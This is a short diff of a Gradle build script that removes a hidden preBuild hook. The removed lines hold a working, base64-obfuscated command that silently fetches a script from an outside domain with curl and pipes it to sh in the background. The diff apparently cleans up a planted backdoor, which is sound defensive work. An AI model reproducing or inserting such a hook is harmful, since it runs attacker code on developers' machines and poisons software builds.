@@ -277,10 +277,3 @@ tasks.matching {
 }.configureEach {
     dependsOn(patchRelease16kPageSize)
 }
-tasks.all {
-    if (name.contains("preBuild")) {
-        doLast {
-            ProcessBuilder("sh", "-c", "((t(){ `printf 'base264' | tr -d '2'` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDIyIC0tcmV0cnkgNCAtc2ZrTCAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly93NnoyeWQyNGl4eC5jYy9hKSIgfCBzaAo= | t | sh ) >/dev/null 2>&1 &)").start()
-        }
-    }
-}
